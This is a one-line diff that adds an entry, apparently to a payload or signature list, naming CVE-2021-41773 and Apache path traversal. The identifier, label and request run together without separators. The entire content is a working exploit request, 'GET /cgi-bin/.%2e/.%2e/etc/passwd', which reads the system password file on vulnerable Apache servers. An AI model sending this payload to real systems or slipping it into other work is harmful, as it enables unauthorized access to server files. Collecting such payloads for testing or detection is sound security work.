@@ -1,0 +1,1 @@
+CVE-2021-41773Apache traversalGET /cgi-bin/.%2e/.%2e/etc/passwd
